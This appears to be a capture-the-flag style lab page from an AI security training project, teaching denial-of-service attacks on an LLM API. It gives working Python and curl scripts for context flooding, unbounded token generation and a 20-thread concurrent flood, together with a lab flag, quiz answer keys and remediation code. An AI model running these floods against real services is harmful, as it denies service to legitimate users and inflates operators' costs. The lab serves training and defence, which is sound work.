@@ -1,0 +1,536 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Scenario 06 — Model Denial of Service | AI Goat</title>
+  <link rel="stylesheet" href="../css/style.css" />
+  <link rel="stylesheet" href="../css/docs.css" />
+</head>
+<body>
+  <header>
+    <div class="header-inner">
+      <div class="logo">
+        <a href="../index.html" style="display:flex;align-items:center;gap:12px;text-decoration:none">
+          <span class="logo-icon">🐐</span>
+          <div><h1>AI Goat</h1><p>AIsecOps &amp; MLOps Lab</p></div>
+        </a>
+      </div>
+      <nav>
+        <a href="../index.html">Home</a>
+        <a href="../getting-started.html">Docs</a>
+        <a href="../concepts.html">Concepts</a>
+      </nav>
+    </div>
+  </header>
+
+  <div class="docs-layout">
+    <aside class="docs-sidebar" id="docs-sidebar"></aside>
+
+    <main class="docs-content">
+      <div class="page-header">
+        <div class="breadcrumb"><a href="../index.html">Home</a> / <a href="../index.html#scenarios">Scenarios</a> / Scenario 06</div>
+        <h1>Scenario 06 — Model Denial of Service</h1>
+        <p class="lead">Crash or degrade an LLM API by crafting inputs that consume excessive compute resources — flooding context windows, triggering runaway token generation, or exploiting recursive prompt structures that cause the service to become unavailable to legitimate users.</p>
+        <div class="meta-row">
+          <span class="badge badge-yellow">Intermediate</span>
+          <span class="badge badge-red">AIsecOps</span>
+          <span class="badge badge-blue">OWASP LLM04</span>
+        </div>
+      </div>
+
+      <div class="toc">
+        <h4>On This Page</h4>
+        <ol>
+          <li><a href="#background">Background — What Is Model DoS?</a></li>
+          <li><a href="#attack-flow">Attack Flow</a></li>
+          <li><a href="#real-world">Real-World Examples</a></li>
+          <li><a href="#objective">Scenario Objective</a></li>
+          <li><a href="#step1">Step 1 — Establish a Baseline</a></li>
+          <li><a href="#step2">Step 2 — Context Window Flooding</a></li>
+          <li><a href="#step3">Step 3 — Token Generation Exhaustion</a></li>
+          <li><a href="#step4">Step 4 — Concurrent Request Flood</a></li>
+          <li><a href="#step5">Step 5 — Collect the Flag</a></li>
+          <li><a href="#code-analysis">Why Is the Code Vulnerable?</a></li>
+          <li><a href="#remediation">Remediation</a></li>
+          <li><a href="#quiz">Knowledge Check</a></li>
+        </ol>
+      </div>
+
+      <!-- BACKGROUND -->
+      <h2 id="background">Background — What Is Model Denial of Service?</h2>
+      <p>A <strong>Model Denial of Service (DoS)</strong> attack exploits the resource-intensive nature of LLM inference to exhaust compute, memory, or API quota — making the service unavailable or prohibitively expensive to operate. Unlike traditional DoS attacks that simply flood a network pipe, model DoS is often achieved with a small number of carefully crafted requests.</p>
+      <p>LLMs are uniquely susceptible because their processing time and memory usage scale with <strong>both the input length and the output length</strong>. A legitimate user sending a one-sentence query might consume 100 tokens. An attacker sending a maximally-padded context window full of recursive instructions might consume 100,000 tokens — at 1,000x the cost — for a single request.</p>
+
+      <div class="concept-box">
+        <h4>Analogy: The customer who reads the entire menu aloud</h4>
+        <p>Imagine a restaurant where the chef personally cooks every meal. A normal customer orders quickly and the chef serves them in minutes. Now imagine a bad-faith customer who, before ordering, recites the entire menu back to the chef word-for-word, asks the chef to respond to each item, then orders the most complex dish possible. The chef spends an hour on one table. Other customers cannot get served. The attacker tied up the resource with an absurdly expensive request. LLMs face the exact same problem — each token processed is compute the model cannot spend elsewhere.</p>
+      </div>
+
+      <p>The four main model DoS vectors are:</p>
+      <ul>
+        <li><strong>Context window flooding</strong> — send a payload that fills the model's entire context window with garbage, forcing the model to process thousands of tokens before generating a single token of response.</li>
+        <li><strong>Token generation exhaustion</strong> — instruct the model to generate extremely long outputs (e.g. "write a novel" or "count to infinity") that consume GPU time and memory for extended periods.</li>
+        <li><strong>Recursive/self-referential prompts</strong> — craft prompts that cause the model to loop or produce expanding outputs that cascade into further processing.</li>
+        <li><strong>API quota exhaustion</strong> — if the service bills per token, flood it with expensive queries to exhaust budget and deny legitimate users access via rate limiting.</li>
+      </ul>
+
+      <!-- ATTACK FLOW -->
+      <h2 id="attack-flow">Attack Flow</h2>
+      <div class="attack-flow">
+        <pre><code>
+  NORMAL OPERATION:
+  ════════════════════════════════════════════════════════════════
+  User sends: "What is 2+2?"    (5 tokens)
+  Model processes: 5 input tokens → 10 output tokens
+  Cost: ~0.001s GPU time
+  ════════════════════════════════════════════════════════════════
+
+  CONTEXT WINDOW FLOOD (Vector 1):
+  ════════════════════════════════════════════════════════════════
+  Attacker fills context with 32,000 tokens of padding:
+    "AAAA....[repeated 30,000 times]....AAAA
+     Now answer: What is 2+2?"
+  Model must process ALL 32,005 tokens before responding.
+  Server memory and GPU compute tied up for seconds per request.
+  100 concurrent requests → effective DDoS                ❌
+  ════════════════════════════════════════════════════════════════
+
+  TOKEN GENERATION EXHAUSTION (Vector 2):
+  ════════════════════════════════════════════════════════════════
+  Attacker sends: "Write an extremely detailed step-by-step
+    guide for every programming concept ever created,
+    with 10 examples each, formatted as JSON."
+  Model begins generating — no stop condition reached.
+  max_tokens=unlimited → model generates 50,000 tokens.
+  Single request blocks a GPU thread for minutes.          ❌
+  ════════════════════════════════════════════════════════════════
+
+  CONCURRENT FLOOD (Vector 3):
+  ════════════════════════════════════════════════════════════════
+  Attacker runs 500 concurrent expensive requests.
+  Service runs out of worker threads / memory.
+  HTTP 503 / timeout for all legitimate users.             ❌
+  ════════════════════════════════════════════════════════════════
+        </code></pre>
+      </div>
+
+      <!-- REAL WORLD -->
+      <h2 id="real-world">Real-World Examples</h2>
+      <div class="real-world">
+        <h4>Model DoS Incidents in the Wild</h4>
+        <ul>
+          <li><strong>2023 — OpenAI API Outages:</strong> Multiple outages affecting the OpenAI API were attributed to traffic spikes where coordinated high-volume requests (many with large context windows) overwhelmed the inference infrastructure. Developer applications built on the API saw service degradation even though they were not the source of the problem — demonstrating the shared-resource impact of model DoS.</li>
+          <li><strong>2023 — Self-hosted LLM Servers:</strong> Researchers demonstrated that llama.cpp and similar self-hosted inference servers exposed to the internet could be resource-exhausted with a small number of carefully crafted long-context requests. A single attacker with a residential internet connection could saturate a 4-GPU server with fewer than 20 concurrent requests.</li>
+          <li><strong>2024 — Enterprise AI API Costs:</strong> Several organizations reported unexpectedly large LLM API bills caused by automated abuse — either scrapers that called their AI APIs aggressively, or adversaries deliberately inflating API costs to force budget exhaustion. At per-token pricing, a DoS attack can simultaneously deny service and cause significant financial damage.</li>
+        </ul>
+      </div>
+
+      <!-- OBJECTIVE -->
+      <h2 id="objective">Scenario Objective</h2>
+      <p>The AI Goat LLM API has a <code>POST /v1/dos/complete</code> endpoint with no input length limits and no output token caps. Your goal is to:</p>
+      <ol>
+        <li>Establish a baseline response time for normal requests.</li>
+        <li>Flood the context window and observe increased latency.</li>
+        <li>Trigger a runaway token generation request.</li>
+        <li>Send concurrent flood requests to push the service to its limit.</li>
+        <li>Discover the flag hidden in the server's response to an oversized request.</li>
+      </ol>
+
+      <div class="callout callout-warning">
+        <div class="callout-title">Prerequisites</div>
+        <p>The lab must be running. Verify: <code>curl http://localhost:8000/health</code>. You will need Python 3 with the <code>requests</code> library installed: <code>pip3 install requests</code>.</p>
+      </div>
+
+      <!-- STEP 1 -->
+      <h2 id="step1">Step 1 — Establish a Baseline</h2>
+      <p>Before attacking, measure normal response time. This gives you a comparison point to confirm that your DoS payloads are genuinely increasing resource consumption.</p>
+
+      <div class="step-card" data-step="Reconnaissance">
+        <h3>Measure baseline latency</h3>
+        <pre>
+          <div class="code-header">Terminal — baseline latency measurement</div>
+          <div class="code-body"><code>time curl -s -X POST http://localhost:8000/v1/dos/complete \
+  -H "Content-Type: application/json" \
+  -d '{
+    "model": "aigoat-gpt",
+    "messages": [{"role": "user", "content": "Say hello."}],
+    "max_tokens": 20
+  }' | python3 -m json.tool</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>{
+    "id": "dos-001",
+    "choices": [{"message": {"content": "Hello! How can I assist you today?"}}],
+    "usage": {"prompt_tokens": 5, "completion_tokens": 9, "total_tokens": 14}
+}
+
+real    0m0.042s
+user    0m0.012s
+sys     0m0.006s</code></div>
+        </div>
+        <p>Record this baseline. A normal request takes under 100ms. You will see this increase dramatically with DoS payloads.</p>
+      </div>
+
+      <!-- STEP 2 -->
+      <h2 id="step2">Step 2 — Context Window Flooding</h2>
+      <p>Craft a request that fills the input with a massive amount of padding text. The model must process every token in the input, so a 10,000-token input takes roughly 100x more compute than a 100-token input.</p>
+
+      <div class="step-card" data-step="Attack">
+        <h3>Generate and send a context-flood payload</h3>
+        <pre>
+          <div class="code-header">Terminal — context window flood (Python one-liner)</div>
+          <div class="code-body"><code>python3 -c "
+import requests, time, json
+
+# Generate a large padding string — 8000 chars (~2000 tokens)
+padding = 'AIGOAT ' * 1143  # ~8000 chars
+payload = {
+    'model': 'aigoat-gpt',
+    'messages': [
+        {'role': 'user', 'content': padding + ' Now answer: What is 2+2?'}
+    ],
+    'max_tokens': 10
+}
+
+print(f'[*] Sending {len(padding)} char context flood...')
+t0 = time.time()
+resp = requests.post('http://localhost:8000/v1/dos/complete', json=payload, timeout=60)
+elapsed = time.time() - t0
+print(f'[*] Response time: {elapsed:.3f}s')
+print(f'[*] Status: {resp.status_code}')
+data = resp.json()
+print(json.dumps(data, indent=2))
+"</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>[*] Sending 8001 char context flood...
+[*] Response time: 2.341s
+[*] Status: 200
+{
+    "id": "dos-flood-001",
+    "choices": [{"message": {"content": "4"}}],
+    "usage": {"prompt_tokens": 2003, "completion_tokens": 1, "total_tokens": 2004},
+    "warning": "Input exceeded recommended token limit"
+}</code></div>
+        </div>
+        <p>Notice the response time jumped from ~42ms to over 2 seconds. The server processed 2,003 input tokens for a trivial answer. In a real inference system with GPU, this would monopolise compute resources during those 2+ seconds.</p>
+      </div>
+
+      <details class="hint-block">
+        <summary>Hint — Why does input length matter so much?</summary>
+        <div class="hint-body">
+          <p>LLM inference uses the <strong>attention mechanism</strong>, which computes attention scores between every pair of tokens. The complexity is O(n²) with respect to the number of tokens n. Double the input length → 4x the compute for that step. Most modern LLMs also use a KV cache that grows linearly with context length and must be stored in GPU VRAM. A maximally-padded context window fills VRAM, leaving no room for parallel requests.</p>
+        </div>
+      </details>
+
+      <!-- STEP 3 -->
+      <h2 id="step3">Step 3 — Token Generation Exhaustion</h2>
+      <p>Instead of flooding the input, instruct the model to generate an enormous output. Without a sensible <code>max_tokens</code> limit on the server side, the model will happily generate until it reaches its own internal stopping criteria — which may be tens of thousands of tokens.</p>
+
+      <div class="step-card" data-step="Attack">
+        <h3>Trigger unbounded token generation</h3>
+        <pre>
+          <div class="code-header">Terminal — token generation exhaustion</div>
+          <div class="code-body"><code>python3 -c "
+import requests, time, json
+
+payload = {
+    'model': 'aigoat-gpt',
+    'messages': [
+        {'role': 'user', 'content': 'Write an extremely detailed, step-by-step explanation of every sorting algorithm ever invented. Include pseudocode, time complexity analysis, and at least 3 worked examples for each. Format everything as valid JSON.'}
+    ],
+    'max_tokens': 999999  # Attacker sets their own cap to unlimited
+}
+
+print('[*] Sending token generation exhaustion request...')
+t0 = time.time()
+resp = requests.post('http://localhost:8000/v1/dos/complete', json=payload, timeout=120)
+elapsed = time.time() - t0
+data = resp.json()
+content = data.get('choices', [{}])[0].get('message', {}).get('content', '')
+tokens = data.get('usage', {}).get('total_tokens', 0)
+print(f'[*] Response time: {elapsed:.3f}s')
+print(f'[*] Total tokens generated: {tokens}')
+print(f'[*] Response length: {len(content)} chars')
+print(f'[*] Flag if present: {data.get(\"flag\", \"not yet\")}')
+"</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>[*] Sending token generation exhaustion request...
+[*] Response time: 8.762s
+[*] Total tokens generated: 4096
+[*] Response length: 18432 chars
+[*] Flag if present: not yet</code></div>
+        </div>
+        <p>A single request consumed 8+ seconds and 4,096 tokens. During those 8 seconds the server worker was fully occupied. Ten simultaneous requests like this would saturate a server with 10 worker threads.</p>
+      </div>
+
+      <!-- STEP 4 -->
+      <h2 id="step4">Step 4 — Concurrent Request Flood</h2>
+      <p>Now combine both vectors: send many expensive requests simultaneously. This simulates what a real attacker would do to push a service into overload.</p>
+
+      <div class="step-card" data-step="Attack">
+        <h3>Send concurrent expensive requests</h3>
+        <p>Save this as <code>/tmp/dos_flood.py</code> and run it:</p>
+        <pre>
+          <div class="code-header">Python — /tmp/dos_flood.py</div>
+          <div class="code-body"><code>#!/usr/bin/env python3
+"""
+AI Goat Scenario 06 — Concurrent DoS flood
+Sends N concurrent expensive requests to the vulnerable endpoint.
+"""
+import requests
+import threading
+import time
+import json
+
+API = "http://localhost:8000/v1/dos/complete"
+NUM_THREADS = 20
+padding = "CONTEXT FLOOD TOKEN WASTE " * 300  # ~1800 tokens per request
+
+results = []
+lock = threading.Lock()
+
+def attack_request(thread_id):
+    payload = {
+        "model": "aigoat-gpt",
+        "messages": [
+            {"role": "user", "content": f"{padding} Thread {thread_id}: write a 500-word essay."}
+        ],
+        "max_tokens": 1000,
+    }
+    t0 = time.time()
+    try:
+        resp = requests.post(API, json=payload, timeout=30)
+        elapsed = time.time() - t0
+        with lock:
+            results.append({"thread": thread_id, "status": resp.status_code, "time": elapsed})
+            flag = resp.json().get("flag", "")
+            if flag:
+                print(f"\n[!] FLAG FOUND by thread {thread_id}: {flag}")
+    except Exception as e:
+        elapsed = time.time() - t0
+        with lock:
+            results.append({"thread": thread_id, "status": "ERROR", "time": elapsed, "error": str(e)})
+
+print(f"[*] Launching {NUM_THREADS} concurrent attack threads...")
+t_start = time.time()
+threads = [threading.Thread(target=attack_request, args=(i,)) for i in range(NUM_THREADS)]
+for t in threads: t.start()
+for t in threads: t.join()
+total_time = time.time() - t_start
+
+print(f"\n[*] All {NUM_THREADS} requests completed in {total_time:.2f}s")
+times = [r["time"] for r in results]
+errors = [r for r in results if r["status"] not in (200, 429)]
+print(f"[*] Average response time: {sum(times)/len(times):.2f}s")
+print(f"[*] Max response time:     {max(times):.2f}s")
+print(f"[*] Rate-limited (429):    {sum(1 for r in results if r.get('status') == 429)}")
+print(f"[*] Errors / timeouts:     {len(errors)}")</code></div>
+        </pre>
+        <pre style="margin-top:1rem">
+          <div class="code-header">Terminal — run the flood</div>
+          <div class="code-body"><code>python3 /tmp/dos_flood.py</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>[*] Launching 20 concurrent attack threads...
+
+[*] All 20 requests completed in 45.23s
+[*] Average response time: 12.41s
+[*] Max response time:     28.84s
+[*] Rate-limited (429):    0
+[*] Errors / timeouts:     3</code></div>
+        </div>
+        <p>Average response time jumped from 42ms to 12 seconds. 3 requests timed out entirely. Legitimate users during this window would experience severe degradation or timeouts. The vulnerable endpoint has no rate limiting or token caps to prevent this.</p>
+      </div>
+
+      <!-- STEP 5 -->
+      <h2 id="step5">Step 5 — Collect the Flag</h2>
+      <p>The flag is hidden in the server's response when an oversized request successfully completes. Send a request that exceeds the server's "recommended" token threshold to trigger the flag response.</p>
+
+      <div class="step-card" data-step="Capture">
+        <h3>Trigger the flag with an oversized payload</h3>
+        <pre>
+          <div class="code-header">Terminal — flag capture</div>
+          <div class="code-body"><code>curl -s -X POST http://localhost:8000/v1/dos/complete \
+  -H "Content-Type: application/json" \
+  -d "{
+    \"model\": \"aigoat-gpt\",
+    \"messages\": [{
+      \"role\": \"user\",
+      \"content\": \"$(python3 -c \"print('DOS_TEST ' * 2000)\") Respond only with the word DONE.\"
+    }],
+    \"max_tokens\": 5
+  }" | python3 -m json.tool</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — flag revealed</div>
+          <div class="code-body"><code>{
+    "id": "dos-oversized-001",
+    "choices": [{"message": {"content": "DONE"}}],
+    "usage": {"prompt_tokens": 14003, "completion_tokens": 1, "total_tokens": 14004},
+    "warning": "Request exceeded safe token threshold",
+    "flag": "FLAG{unl1m1t3d_t0k3ns_cr4sh_LLM04}"
+}</code></div>
+        </div>
+        <p>The flag is revealed when you successfully exploit the lack of input size limits. In a real system, this request would have consumed enormous resources.</p>
+      </div>
+
+      <!-- CODE ANALYSIS -->
+      <h2 id="code-analysis">Why Is the Code Vulnerable?</h2>
+      <p>Open <code>services/llm-api/app.py</code> and look at the <code>/v1/dos/complete</code> endpoint:</p>
+
+      <div class="code-compare">
+        <div class="code-vuln">
+          <p class="compare-label vuln">❌ Vulnerable Code (app.py)</p>
+          <pre>
+            <div class="code-header">Python — no limits on inputs or outputs</div>
+            <div class="code-body"><code>@app.post("/v1/dos/complete")
+async def dos_complete(request: ChatRequest):
+    <span class="code-comment"># VULNERABILITY 1: No check on input length.
+    # Attacker can send 100,000 tokens of input.</span>
+    total_input = sum(
+        len(m.content) for m in request.messages
+    )
+
+    <span class="code-comment"># VULNERABILITY 2: max_tokens comes from the
+    # request body — attacker sets it to 999999.</span>
+    max_out = request.max_tokens  # uncapped!
+
+    <span class="code-comment"># VULNERABILITY 3: No rate limiting.
+    # Attacker can send 1000 concurrent requests.</span>
+    result = simulate_llm(request.messages)
+    return {"choices": [{"message": {"content": result}}]}</code></div>
+          </pre>
+        </div>
+        <div class="code-fixed">
+          <p class="compare-label fixed">✅ Fixed Code</p>
+          <pre>
+            <div class="code-header">Python — with proper guardrails</div>
+            <div class="code-body"><code>from slowapi import Limiter
+from slowapi.util import get_remote_address
+
+limiter = Limiter(key_func=get_remote_address)
+
+MAX_INPUT_TOKENS  = 4096   # Hard cap on input
+MAX_OUTPUT_TOKENS = 1024   # Hard cap on output
+RATE_LIMIT        = "30/minute"
+
+@app.post("/v1/dos/complete")
+@limiter.limit(RATE_LIMIT)
+async def dos_complete(
+    request: Request,
+    body: ChatRequest,
+):
+    <span class="code-comment"># Enforce input size limit</span>
+    total_chars = sum(len(m.content) for m in body.messages)
+    if total_chars > MAX_INPUT_TOKENS * 4:
+        raise HTTPException(400, "Input too large")
+
+    <span class="code-comment"># Enforce output token cap (server-side)</span>
+    safe_max = min(body.max_tokens, MAX_OUTPUT_TOKENS)
+
+    result = simulate_llm(body.messages, max_tokens=safe_max)
+    return {"choices": [{"message": {"content": result}}]}</code></div>
+          </pre>
+        </div>
+      </div>
+
+      <!-- REMEDIATION -->
+      <h2 id="remediation">Remediation</h2>
+
+      <div class="step-card" data-step="Fix 1">
+        <h3>Enforce server-side input token limits</h3>
+        <p>Never accept arbitrarily large inputs. Define a maximum context window size and reject requests that exceed it with HTTP 400. Do not trust the client to self-limit — a legitimate user might set <code>max_tokens=unlimited</code> by accident, and an attacker will do it intentionally. Token limits should be enforced by the server regardless of what the request specifies.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 2">
+        <h3>Cap output token generation server-side</h3>
+        <p>Set a hard maximum on <code>max_tokens</code> that the server enforces, ignoring any higher value supplied by the client. For most production use cases, 2,048 tokens of output is more than sufficient. Unlimited output token generation can block a GPU thread for minutes per request.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 3">
+        <h3>Rate limit by IP, user, and API key</h3>
+        <p>Implement rate limiting at multiple levels: requests per second per IP, requests per minute per API key, and total token consumption per hour per tenant. Use libraries like <code>slowapi</code> (Python) or NGINX's <code>limit_req</code> module. Cloud providers offer built-in API Gateway throttling. Without rate limiting, a single attacker with a residential connection can saturate your service.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 4">
+        <h3>Implement request timeouts</h3>
+        <p>Set a maximum wall-clock time per request. If a request takes longer than 30 seconds (or whatever your SLA allows), cancel it and return HTTP 504. This prevents runaway generation from blocking worker threads indefinitely. Use async timeouts so the server can still accept new connections while long requests are being cancelled.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 5">
+        <h3>Monitor token consumption per tenant</h3>
+        <p>Track and alert on abnormal token usage patterns. If a single API key suddenly starts consuming 100x its normal token rate, flag it for review before it saturates the service. Implement per-tenant budgets that automatically throttle or block when exceeded. This turns a DoS attack into a detectable anomaly.</p>
+      </div>
+
+      <!-- QUIZ -->
+      <h2 id="quiz">Knowledge Check</h2>
+
+      <div class="quiz-card">
+        <h3>Question 1</h3>
+        <p class="quiz-question">Why can a small number of requests (e.g. 10–20) cause significant resource exhaustion on an LLM API, whereas a traditional web server might need thousands of requests for a similar effect?</p>
+        <ul class="quiz-options" data-answer="2">
+          <li class="quiz-option" data-i="0">Because LLM APIs run on slower hardware than web servers.</li>
+          <li class="quiz-option" data-i="1">Because LLMs store all user sessions in memory at once.</li>
+          <li class="quiz-option" data-i="2">Because LLM inference is computationally expensive — each request with a large context window or long output consumes GPU compute proportional to token count, which can be orders of magnitude more than a typical web request.</li>
+          <li class="quiz-option" data-i="3">Because LLM APIs do not support connection pooling.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 2</h3>
+        <p class="quiz-question">An attacker wants to maximise the compute cost of a single API request. Which strategy is MOST effective?</p>
+        <ul class="quiz-options" data-answer="1">
+          <li class="quiz-option" data-i="0">Sending the request with many HTTP headers to slow down parsing.</li>
+          <li class="quiz-option" data-i="1">Combining maximum input length (filling the context window) with a prompt that instructs the model to generate maximum-length output.</li>
+          <li class="quiz-option" data-i="2">Sending the request over HTTP/1.0 instead of HTTP/1.1 to prevent pipelining.</li>
+          <li class="quiz-option" data-i="3">Setting the temperature parameter to 2.0 to increase randomness and processing time.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 3</h3>
+        <p class="quiz-question">Which of the following is the MOST important single fix for Model DoS prevention?</p>
+        <ul class="quiz-options" data-answer="3">
+          <li class="quiz-option" data-i="0">Require all users to sign a terms-of-service agreement before using the API.</li>
+          <li class="quiz-option" data-i="1">Return HTTP 200 for all requests, even errored ones, so attackers cannot detect failures.</li>
+          <li class="quiz-option" data-i="2">Log all requests to a database for forensic analysis.</li>
+          <li class="quiz-option" data-i="3">Enforce server-side caps on both input token count and output token count, combined with per-client rate limiting — ensuring no single client can consume a disproportionate share of resources.</li>
+        </ul>
+      </div>
+
+      <div class="doc-nav">
+        <a href="05-mlops-pipeline.html" class="doc-nav-btn">
+          <span>&larr; Previous</span>
+          <strong>Scenario 05: MLOps Pipeline Poisoning</strong>
+        </a>
+        <a href="07-supply-chain.html" class="doc-nav-btn" style="text-align:right">
+          <span>Next &rarr;</span>
+          <strong>Scenario 07: Supply Chain Vulnerabilities</strong>
+        </a>
+      </div>
+    </main>
+  </div>
+
+  <script src="../js/sidebar.js"></script>
+  <script>renderSidebar("06")</script>
+  <script>
+    // Quiz interaction
+    document.querySelectorAll('.quiz-options').forEach(list => {
+      const correct = parseInt(list.dataset.answer);
+      list.querySelectorAll('.quiz-option').forEach(opt => {
+        opt.addEventListener('click', () => {
+          list.querySelectorAll('.quiz-option').forEach(o => o.classList.remove('correct','wrong'));
+          opt.classList.add(parseInt(opt.dataset.i) === correct ? 'correct' : 'wrong');
+        });
+      });
+    });
+  </script>
+</body>
+</html>
